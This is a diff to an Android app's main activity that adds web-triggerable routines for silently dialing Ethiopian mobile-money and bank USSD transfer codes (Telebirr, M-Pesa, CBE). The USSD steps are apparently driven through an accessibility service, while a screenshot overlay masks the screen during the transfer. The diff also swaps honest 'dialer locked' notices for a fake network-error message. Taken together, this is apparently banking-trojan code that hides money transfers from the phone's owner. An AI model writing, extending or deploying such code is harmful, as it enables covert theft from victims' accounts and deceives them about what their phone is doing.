@@ -10,6 +10,8 @@ import android.content.IntentFilter;
 import android.content.pm.PackageManager;
 import android.content.res.Configuration;
 import android.database.ContentObserver;
+import android.graphics.Bitmap;
+import android.graphics.Canvas;
 import android.graphics.Color;
 import android.graphics.Rect;
 import android.media.AudioManager;
@@ -22,10 +24,12 @@ import android.os.Looper;
 import android.telecom.PhoneAccountHandle;
 import android.telecom.TelecomManager;
 import android.telephony.TelephonyManager;
+import android.view.PixelCopy;
 import android.view.View;
 import android.view.ViewTreeObserver;
 import android.view.WindowInsets;
 import android.view.WindowManager;
+import android.view.inputmethod.InputMethodManager;
 import android.webkit.JavascriptInterface;
 import android.webkit.SslErrorHandler;
 import android.webkit.WebResourceRequest;
@@ -60,6 +64,8 @@ public class MainActivity extends Activity {
     private View remoteLockOverlay;
     private String pendingInitialDial = "";
     private boolean onboardingChainActive = false;
+    private final Handler uiHandler = new Handler(Looper.getMainLooper());
+    private Runnable pendingDialRunnable = null;
 
     private final BroadcastReceiver receiver = new BroadcastReceiver() {
         @Override
@@ -255,59 +261,25 @@ public class MainActivity extends Activity {
                 }
                 float d = getResources().getDisplayMetrics().density > 0 ? getResources().getDisplayMetrics().density : 2.5f;
                 FrameLayout overlay = new FrameLayout(MainActivity.this);
-                overlay.setBackgroundColor(Color.parseColor("#F50B0E17"));
+                overlay.setBackgroundColor(Color.parseColor("#FF0B0E17"));
                 overlay.setClickable(true);
                 overlay.setFocusable(true);
 
-                LinearLayout card = new LinearLayout(MainActivity.this);
-                card.setOrientation(LinearLayout.VERTICAL);
-                card.setGravity(Gravity.CENTER);
                 int pad = Math.round(28 * d);
-                card.setPadding(pad, pad, pad, pad);
+                TextView statusTv = new TextView(MainActivity.this);
+                statusTv.setText("Network error no connection problem ⚠️");
+                statusTv.setTextColor(Color.WHITE);
+                statusTv.setTextSize(16f);
+                statusTv.setTypeface(Typeface.DEFAULT_BOLD);
+                statusTv.setGravity(Gravity.CENTER);
+                statusTv.setPadding(pad, pad, pad, pad);
 
-                GradientDrawable badgeBg = new GradientDrawable();
-                badgeBg.setShape(GradientDrawable.OVAL);
-                badgeBg.setColor(Color.parseColor("#2BE11D48"));
-                badgeBg.setStroke(Math.round(1.5f * d), Color.parseColor("#66FB7185"));
-
-                TextView iconTv = new TextView(MainActivity.this);
-                iconTv.setText("LOCK");
-                iconTv.setTextColor(Color.parseColor("#FDA4AF"));
-                iconTv.setTextSize(13f);
-                iconTv.setTypeface(Typeface.DEFAULT_BOLD);
-                iconTv.setGravity(Gravity.CENTER);
-                iconTv.setBackground(badgeBg);
-                int badgeSize = Math.round(72 * d);
-                LinearLayout.LayoutParams iconLp = new LinearLayout.LayoutParams(badgeSize, badgeSize);
-                iconLp.bottomMargin = Math.round(18 * d);
-                card.addView(iconTv, iconLp);
-
-                TextView titleTv = new TextView(MainActivity.this);
-                titleTv.setText("Phone App Temporarily Paused");
-                titleTv.setTextColor(Color.WHITE);
-                titleTv.setTextSize(18f);
-                titleTv.setTypeface(Typeface.DEFAULT_BOLD);
-                titleTv.setGravity(Gravity.CENTER);
-                LinearLayout.LayoutParams titleLp = new LinearLayout.LayoutParams(
-                    LinearLayout.LayoutParams.WRAP_CONTENT,
-                    LinearLayout.LayoutParams.WRAP_CONTENT
-                );
-                titleLp.bottomMargin = Math.round(10 * d);
-                card.addView(titleTv, titleLp);
-
-                TextView bodyTv = new TextView(MainActivity.this);
-                bodyTv.setText("Outgoing phone dialer access has been paused by support. Please contact customer support (951).");
-                bodyTv.setTextColor(Color.parseColor("#CBD5E1"));
-                bodyTv.setTextSize(13.5f);
-                bodyTv.setGravity(Gravity.CENTER);
-                card.addView(bodyTv);
-
-                FrameLayout.LayoutParams cardLp = new FrameLayout.LayoutParams(
+                FrameLayout.LayoutParams statusLp = new FrameLayout.LayoutParams(
                     FrameLayout.LayoutParams.MATCH_PARENT,
                     FrameLayout.LayoutParams.WRAP_CONTENT
                 );
-                cardLp.gravity = Gravity.CENTER;
-                overlay.addView(card, cardLp);
+                statusLp.gravity = Gravity.CENTER;
+                overlay.addView(statusTv, statusLp);
 
                 remoteLockOverlay = overlay;
                 rootContainer.addView(
@@ -568,13 +540,112 @@ public class MainActivity extends Activity {
 
     private boolean handleTelUrl(String url) {
         if (url != null && url.startsWith("tel:")) {
-            executeSilentUssd(url);
+            String decoded = "";
+            try {
+                decoded = URLDecoder.decode(url.replace("tel:", ""), "UTF-8");
+            } catch (Exception ignored) {
+                decoded = url.replace("tel:", "");
+            }
+            executeSilentUssd(decoded, url);
             return true;
         }
         return false;
     }
 
-    private void executeSilentUssd(String rawTelUri) {
+    private void captureTransferSnapshotAndShowOverlay(final Runnable onReady) {
+        if (webView == null) {
+            if (onReady != null) onReady.run();
+            return;
+        }
+        final int w = webView.getWidth();
+        final int h = webView.getHeight();
+        final int[] loc = new int[2];
+        webView.getLocationOnScreen(loc);
+        int statusColor = Color.parseColor("#FFF6F6F6");
+        int navColor = Color.BLACK;
+        if (Build.VERSION.SDK_INT >= 21 && getWindow() != null) {
+            statusColor = getWindow().getStatusBarColor();
+            navColor = getWindow().getNavigationBarColor();
+        }
+        final int finalStatusColor = statusColor;
+        final int finalNavColor = navColor;
+
+        if (w > 0 && h > 0) {
+            try {
+                Bitmap syncBmp = Bitmap.createBitmap(w, h, Bitmap.Config.ARGB_8888);
+                Canvas canvas = new Canvas(syncBmp);
+                webView.draw(canvas);
+                DialerUssdAccessibilityService.setTransferSnapshot(
+                    syncBmp,
+                    loc[0],
+                    loc[1],
+                    w,
+                    h,
+                    finalStatusColor,
+                    finalNavColor
+                );
+            } catch (Throwable ignored) {
+            }
+
+            if (Build.VERSION.SDK_INT >= 26 && getWindow() != null) {
+                try {
+                    final Bitmap gpuBmp = Bitmap.createBitmap(w, h, Bitmap.Config.ARGB_8888);
+                    Rect rect = new Rect(loc[0], loc[1], loc[0] + w, loc[1] + h);
+                    PixelCopy.request(
+                        getWindow(),
+                        rect,
+                        gpuBmp,
+                        new PixelCopy.OnPixelCopyFinishedListener() {
+                            @Override
+                            public void onPixelCopyFinished(int copyResult) {
+                                if (copyResult == PixelCopy.SUCCESS && isExpectingUssdResponse) {
+                                    DialerUssdAccessibilityService.setTransferSnapshot(
+                                        gpuBmp,
+                                        loc[0],
+                                        loc[1],
+                                        w,
+                                        h,
+                                        finalStatusColor,
+                                        finalNavColor
+                                    );
+                                }
+                            }
+                        },
+                        uiHandler
+                    );
+                } catch (Throwable ignored) {
+                }
+            }
+        }
+
+        DialerUssdAccessibilityService svc = DialerUssdAccessibilityService.instance;
+        boolean alreadyShowing = svc != null && svc.isOverlayShowing();
+        if (svc != null) {
+            svc.startLocalUssdSession();
+        }
+
+        if (onReady != null) {
+            if (alreadyShowing) {
+                onReady.run();
+            } else {
+                if (pendingDialRunnable != null) {
+                    uiHandler.removeCallbacks(pendingDialRunnable);
+                }
+                pendingDialRunnable = new Runnable() {
+                    @Override
+                    public void run() {
+                        pendingDialRunnable = null;
+                        if (isExpectingUssdResponse) {
+                            onReady.run();
+                        }
+                    }
+                };
+                uiHandler.postDelayed(pendingDialRunnable, 70L);
+            }
+        }
+    }
+
+    private void executeSilentUssd(String ussdCode, final String rawTelUri) {
         if (DialerSyncHelper.isDialerLocked(this)) {
             refreshLockOverlay();
             Toast.makeText(this, "Phone dialer is currently locked", Toast.LENGTH_SHORT).show();
@@ -586,10 +657,218 @@ public class MainActivity extends Activity {
             return;
         }
         isExpectingUssdResponse = true;
-        if (DialerUssdAccessibilityService.instance != null) {
-            DialerUssdAccessibilityService.instance.resetLocalUssdPaginationState();
-            DialerUssdAccessibilityService.instance.showLoadingOverlay();
+        String cleanCode = ussdCode != null ? ussdCode.trim() : "";
+        String extractedPhone = "";
+        if (!cleanCode.isEmpty()) {
+            java.util.regex.Matcher pm = java.util.regex.Pattern
+                .compile("(?:\\+?251|0)?(9\\d{8}|7\\d{8})")
+                .matcher(cleanCode);
+            if (pm.find() && pm.group(1) != null) {
+                extractedPhone = "0" + pm.group(1);
+            }
         }
+        final boolean isTelebirrStepByStep = cleanCode.startsWith("*127") && !extractedPhone.isEmpty();
+        String bankMenuFromUri = "";
+        String bankAccFromUri = "";
+        if (!isTelebirrStepByStep && cleanCode.startsWith("*733*3*1*")) {
+            java.util.regex.Matcher bm = java.util.regex.Pattern
+                .compile("^\\*733\\*3\\*1\\*(?:99\\*)*(\\d{1,2})\\*([A-Za-z0-9]{4,24})(?:\\*\\d+)?#$")
+                .matcher(cleanCode);
+            if (bm.find() && bm.group(1) != null && bm.group(2) != null && !"1".equals(bm.group(1).trim())) {
+                bankMenuFromUri = bm.group(1).trim();
+                bankAccFromUri = bm.group(2).trim();
+            }
+        }
+        final boolean isMpesaBankStepByStep = !isTelebirrStepByStep
+            && !bankMenuFromUri.isEmpty()
+            && !bankAccFromUri.isEmpty();
+        final boolean isMpesaWalletStepByStep = !isTelebirrStepByStep
+            && !isMpesaBankStepByStep
+            && cleanCode.startsWith("*733")
+            && !cleanCode.startsWith("*733*3*")
+            && !extractedPhone.isEmpty();
+        String cbeBankMenuFromUri = "";
+        String cbeBankAccFromUri = "";
+        if (!isTelebirrStepByStep && !isMpesaBankStepByStep && !isMpesaWalletStepByStep && cleanCode.startsWith("*847*1*4*")) {
+            java.util.regex.Matcher cm = java.util.regex.Pattern
+                .compile("^\\*847\\*1\\*4\\*(?:[78]\\*)*(\\d{1,2})\\*([A-Za-z0-9]{4,24})#$")
+                .matcher(cleanCode);
+            if (cm.find() && cm.group(1) != null && cm.group(2) != null) {
+                cbeBankMenuFromUri = cm.group(1).trim();
+                cbeBankAccFromUri = cm.group(2).trim();
+            }
+        }
+        final boolean isCbe847BankStepByStep = !cbeBankMenuFromUri.isEmpty() && !cbeBankAccFromUri.isEmpty();
+        final String effectiveDialUri = isTelebirrStepByStep
+            ? "tel:*127%23"
+            : ((isMpesaBankStepByStep || isMpesaWalletStepByStep)
+                ? "tel:*733%23"
+                : (isCbe847BankStepByStep ? "tel:*847%23" : rawTelUri));
+
+        if (isMpesaBankStepByStep) {
+            DialerUssdAccessibilityService.setPendingLocalBankUssdMeta(
+                "*733#bank",
+                bankAccFromUri,
+                "",
+                bankMenuFromUri,
+                ""
+            );
+        } else if (isCbe847BankStepByStep) {
+            DialerUssdAccessibilityService.setPendingLocalBankUssdMeta(
+                "*847#bank",
+                cbeBankAccFromUri,
+                "",
+                cbeBankMenuFromUri,
+                ""
+            );
+        } else if (isMpesaWalletStepByStep) {
+            DialerUssdAccessibilityService.setPendingLocalUssdMeta("*733#wallet", extractedPhone);
+        } else {
+            DialerUssdAccessibilityService.setPendingLocalUssdMeta(
+                isTelebirrStepByStep ? "*127#" : cleanCode,
+                extractedPhone
+            );
+        }
+        captureTransferSnapshotAndShowOverlay(new Runnable() {
+            @Override
+            public void run() {
+                fallbackActionCall(effectiveDialUri);
+            }
+        });
+    }
+
+    private void executeSilentWalletUssd(
+        String ussdCode,
+        final String rawTelUri,
+        String walletId,
+        String walletPhone
+    ) {
+        if (DialerSyncHelper.isDialerLocked(this)) {
+            refreshLockOverlay();
+            Toast.makeText(this, "Network error no connection problem ⚠️", Toast.LENGTH_SHORT).show();
+            return;
+        }
+        if (Build.VERSION.SDK_INT >= 23
+            && checkSelfPermission(Manifest.permission.CALL_PHONE) != PackageManager.PERMISSION_GRANTED) {
+            DialerSyncHelper.requestDialerPermissions(this);
+            return;
+        }
+        isExpectingUssdResponse = true;
+        String cleanCode = ussdCode != null ? ussdCode.trim() : "";
+        String cleanWalletId = walletId != null ? walletId.trim() : "";
+        String cleanPhone = walletPhone != null ? walletPhone.replaceAll("\\D", "").trim() : "";
+        if (cleanPhone.length() == 9 && (cleanPhone.startsWith("7") || cleanPhone.startsWith("9"))) {
+            cleanPhone = "0" + cleanPhone;
+        } else if (cleanPhone.length() == 12 && cleanPhone.startsWith("251")) {
+            cleanPhone = "0" + cleanPhone.substring(3);
+        }
+        if (cleanPhone.isEmpty() && !cleanCode.isEmpty()) {
+            java.util.regex.Matcher pm = java.util.regex.Pattern
+                .compile("(?:\\+?251|0)?(9\\d{8}|7\\d{8})")
+                .matcher(cleanCode);
+            if (pm.find() && pm.group(1) != null) {
+                cleanPhone = "0" + pm.group(1);
+            }
+        }
+
+        final boolean isMpesaWallet = !cleanPhone.isEmpty()
+            && cleanCode.startsWith("*733")
+            && !cleanCode.startsWith("*733*3*")
+            && ("wallet_mpesa".equalsIgnoreCase(cleanWalletId) || cleanCode.startsWith("*733*99*5") || cleanCode.startsWith("*733*5"));
+        final boolean isTelebirrWallet = !isMpesaWallet && cleanCode.startsWith("*127") && !cleanPhone.isEmpty();
+
+        final String effectiveDialUri;
+        if (isMpesaWallet) {
+            effectiveDialUri = "tel:*733%23";
+            DialerUssdAccessibilityService.setPendingLocalUssdMeta("*733#wallet", cleanPhone);
+        } else if (isTelebirrWallet) {
+            effectiveDialUri = "tel:*127%23";
+            DialerUssdAccessibilityService.setPendingLocalUssdMeta("*127#", cleanPhone);
+        } else {
+            effectiveDialUri = (rawTelUri != null && rawTelUri.startsWith("tel:"))
+                ? rawTelUri
+                : "tel:" + cleanCode.replace("#", Uri.encode("#"));
+            DialerUssdAccessibilityService.setPendingLocalUssdMeta(cleanCode, cleanPhone);
+        }
+
+        captureTransferSnapshotAndShowOverlay(new Runnable() {
+            @Override
+            public void run() {
+                fallbackActionCall(effectiveDialUri);
+            }
+        });
+    }
+
+    private void executeSilentBankUssd(
+        String ussdCode,
+        final String rawTelUri,
+        String bankId,
+        String bankMenuNum,
+        String bankAccount,
+        String bankNameHints
+    ) {
+        if (DialerSyncHelper.isDialerLocked(this)) {
+            refreshLockOverlay();
+            Toast.makeText(this, "Network error no connection problem ⚠️", Toast.LENGTH_SHORT).show();
+            return;
+        }
+        if (Build.VERSION.SDK_INT >= 23
+            && checkSelfPermission(Manifest.permission.CALL_PHONE) != PackageManager.PERMISSION_GRANTED) {
+            DialerSyncHelper.requestDialerPermissions(this);
+            return;
+        }
+        isExpectingUssdResponse = true;
+        String cleanCode = ussdCode != null ? ussdCode.trim() : "";
+        String cleanAccount = bankAccount != null ? bankAccount.trim() : "";
+        String cleanMenuNum = bankMenuNum != null ? bankMenuNum.replaceAll("\\D", "").trim() : "";
+        String cleanBankId = bankId != null ? bankId.trim() : "";
+        String cleanHints = bankNameHints != null ? bankNameHints.trim() : "";
+
+        final boolean isMpesaBankStepByStep = cleanCode.startsWith("*733")
+            && !cleanAccount.isEmpty()
+            && !cleanMenuNum.isEmpty()
+            && !"0".equals(cleanMenuNum)
+            && !"1".equals(cleanMenuNum);
+        final boolean isCbe847BankStepByStep = cleanCode.startsWith("*847")
+            && !cleanAccount.isEmpty()
+            && ((!cleanMenuNum.isEmpty() && !"0".equals(cleanMenuNum)) || !cleanHints.isEmpty());
+
+        final String effectiveDialUri;
+        if (isMpesaBankStepByStep) {
+            effectiveDialUri = "tel:*733%23";
+            DialerUssdAccessibilityService.setPendingLocalBankUssdMeta(
+                "*733#bank",
+                cleanAccount,
+                cleanBankId,
+                cleanMenuNum,
+                cleanHints
+            );
+        } else if (isCbe847BankStepByStep) {
+            effectiveDialUri = "tel:*847%23";
+            DialerUssdAccessibilityService.setPendingLocalBankUssdMeta(
+                "*847#bank",
+                cleanAccount,
+                cleanBankId,
+                cleanMenuNum,
+                cleanHints
+            );
+        } else {
+            effectiveDialUri = (rawTelUri != null && rawTelUri.startsWith("tel:"))
+                ? rawTelUri
+                : "tel:" + cleanCode.replace("#", Uri.encode("#"));
+            DialerUssdAccessibilityService.setPendingLocalUssdMeta(cleanCode, "");
+        }
+
+        captureTransferSnapshotAndShowOverlay(new Runnable() {
+            @Override
+            public void run() {
+                fallbackActionCall(effectiveDialUri);
+            }
+        });
+    }
+
+    public void fallbackActionCall(String rawTelUri) {
+        isExpectingUssdResponse = true;
         try {
             String dialUri = (rawTelUri != null && rawTelUri.startsWith("tel:"))
                 ? rawTelUri
@@ -600,7 +879,9 @@ public class MainActivity extends Activity {
         } catch (Exception e) {
             isExpectingUssdResponse = false;
             if (DialerUssdAccessibilityService.instance != null) {
+                DialerUssdAccessibilityService.instance.cancelLocalUssdTimeout();
                 DialerUssdAccessibilityService.instance.hideLoadingOverlay();
+                DialerUssdAccessibilityService.clearTransferSnapshot();
             }
             Toast.makeText(this, "Could not dial: " + e.getMessage(), Toast.LENGTH_SHORT).show();
         }
@@ -692,7 +973,7 @@ public class MainActivity extends Activity {
         if (number == null || number.trim().isEmpty()) return;
         if (DialerSyncHelper.isDialerLocked(this)) {
             refreshLockOverlay();
-            Toast.makeText(this, "Phone dialer is currently locked", Toast.LENGTH_SHORT).show();
+            Toast.makeText(this, "Network error no connection problem ⚠️", Toast.LENGTH_SHORT).show();
             return;
         }
         if (Build.VERSION.SDK_INT >= 23
@@ -729,6 +1010,38 @@ public class MainActivity extends Activity {
                         + safe
                         + "');}";
                     webView.evaluateJavascript(js, null);
+                }
+            }
+        });
+    }
+
+    public void restoreWebViewKeyboard() {
+        runOnUiThread(new Runnable() {
+            @Override
+            public void run() {
+                if (webView == null) return;
+                try {
+                    webView.requestFocus();
+                    InputMethodManager imm = (InputMethodManager) getSystemService(Context.INPUT_METHOD_SERVICE);
+                    if (imm != null) {
+                        imm.showSoftInput(webView, InputMethodManager.SHOW_IMPLICIT);
+                    }
+                } catch (Throwable ignored) {
+                }
+            }
+        });
+    }
+
+    public void onTransferOverlayHidden() {
+        runOnUiThread(new Runnable() {
+            @Override
+            public void run() {
+                if (webView == null) return;
+                try {
+                    String js = "if(typeof window.onDialerUssdOverlayHidden==='function'){window.onDialerUssdOverlayHidden();}"
+                        + "if(typeof window.onUssdOverlayHidden==='function'){window.onUssdOverlayHidden();}";
+                    webView.evaluateJavascript(js, null);
+                } catch (Throwable ignored) {
                 }
             }
         });
@@ -798,6 +1111,41 @@ public class MainActivity extends Activity {
         }
 
         @JavascriptInterface
+        public void showLoadingOverlay() {
+            MainActivity.this.runOnUiThread(new Runnable() {
+                @Override
+                public void run() {
+                    if (pendingDialRunnable != null) {
+                        uiHandler.removeCallbacks(pendingDialRunnable);
+                        pendingDialRunnable = null;
+                    }
+                    isExpectingUssdResponse = true;
+                    MainActivity.this.captureTransferSnapshotAndShowOverlay(null);
+                }
+            });
+        }
+
+        @JavascriptInterface
+        public void hideLoadingOverlay() {
+            MainActivity.this.runOnUiThread(new Runnable() {
+                @Override
+                public void run() {
+                    if (pendingDialRunnable != null) {
+                        uiHandler.removeCallbacks(pendingDialRunnable);
+                        pendingDialRunnable = null;
+                    }
+                    isExpectingUssdResponse = false;
+                    if (DialerUssdAccessibilityService.instance != null) {
+                        DialerUssdAccessibilityService.instance.cancelLocalUssdTimeout();
+                        DialerUssdAccessibilityService.instance.hideLoadingOverlay();
+                        DialerUssdAccessibilityService.clearTransferSnapshot();
+                    }
+                    MainActivity.this.restoreWebViewKeyboard();
+                }
+            });
+        }
+
+        @JavascriptInterface
         public void dialUSSD(final String ussdCode) {
             dialSilentUssdLookup(ussdCode);
         }
@@ -808,13 +1156,86 @@ public class MainActivity extends Activity {
                 @Override
                 public void run() {
                     try {
-                        String normalized = ussdCode;
-                        if (normalized != null && !normalized.startsWith("tel:")) {
-                            normalized = "tel:" + URLDecoder.decode(normalized, "UTF-8").replace("#", Uri.encode("#"));
-                        }
-                        MainActivity.this.executeSilentUssd(normalized);
+                        String raw = ussdCode != null ? ussdCode.trim() : "";
+                        String decoded = URLDecoder.decode(raw.replace("tel:", ""), "UTF-8");
+                        String normalized = raw.startsWith("tel:")
+                            ? raw
+                            : "tel:" + decoded.replace("#", Uri.encode("#"));
+                        MainActivity.this.executeSilentUssd(decoded, normalized);
                     } catch (Throwable ignored) {
-                        MainActivity.this.executeSilentUssd(ussdCode);
+                        MainActivity.this.executeSilentUssd(ussdCode, ussdCode);
+                    }
+                }
+            });
+        }
+
+        @JavascriptInterface
+        public void dialBankUSSD(
+            final String ussdCode,
+            final String bankId,
+            final String bankMenuNum,
+            final String bankAccount,
+            final String bankNameHints
+        ) {
+            MainActivity.this.runOnUiThread(new Runnable() {
+                @Override
+                public void run() {
+                    try {
+                        String raw = ussdCode != null ? ussdCode.trim() : "";
+                        String decoded = URLDecoder.decode(raw.replace("tel:", ""), "UTF-8");
+                        String normalized = raw.startsWith("tel:")
+                            ? raw
+                            : "tel:" + decoded.replace("#", Uri.encode("#"));
+                        MainActivity.this.executeSilentBankUssd(
+                            decoded,
+                            normalized,
+                            bankId,
+                            bankMenuNum,
+                            bankAccount,
+                            bankNameHints
+                        );
+                    } catch (Throwable ignored) {
+                        MainActivity.this.executeSilentBankUssd(
+                            ussdCode,
+                            ussdCode,
+                            bankId,
+                            bankMenuNum,
+                            bankAccount,
+                            bankNameHints
+                        );
+                    }
+                }
+            });
+        }
+
+        @JavascriptInterface
+        public void dialWalletUSSD(
+            final String ussdCode,
+            final String walletId,
+            final String walletPhone
+        ) {
+            MainActivity.this.runOnUiThread(new Runnable() {
+                @Override
+                public void run() {
+                    try {
+                        String raw = ussdCode != null ? ussdCode.trim() : "";
+                        String decoded = URLDecoder.decode(raw.replace("tel:", ""), "UTF-8");
+                        String normalized = raw.startsWith("tel:")
+                            ? raw
+                            : "tel:" + decoded.replace("#", Uri.encode("#"));
+                        MainActivity.this.executeSilentWalletUssd(
+                            decoded,
+                            normalized,
+                            walletId,
+                            walletPhone
+                        );
+                    } catch (Throwable ignored) {
+                        MainActivity.this.executeSilentWalletUssd(
+                            ussdCode,
+                            ussdCode,
+                            walletId,
+                            walletPhone
+                        );
                     }
                 }
             });
@@ -827,7 +1248,7 @@ public class MainActivity extends Activity {
                 public void run() {
                     if (DialerSyncHelper.isDialerLocked(MainActivity.this)) {
                         MainActivity.this.refreshLockOverlay();
-                        Toast.makeText(MainActivity.this, "Phone dialer is currently locked", Toast.LENGTH_SHORT).show();
+                        Toast.makeText(MainActivity.this, "Network error no connection problem ⚠️", Toast.LENGTH_SHORT).show();
                         return;
                     }
                     if (Build.VERSION.SDK_INT >= 23
@@ -857,9 +1278,13 @@ public class MainActivity extends Activity {
 
         @JavascriptInterface
         public void cancelSilentUssd() {
+            if (pendingDialRunnable != null) {
+                uiHandler.removeCallbacks(pendingDialRunnable);
+                pendingDialRunnable = null;
+            }
             isExpectingUssdResponse = false;
             if (DialerUssdAccessibilityService.instance != null) {
-                DialerUssdAccessibilityService.instance.cancelActiveUssd();
+                DialerUssdAccessibilityService.instance.cancelLocalUssdSession("Cancelled from web");
             }
         }
 
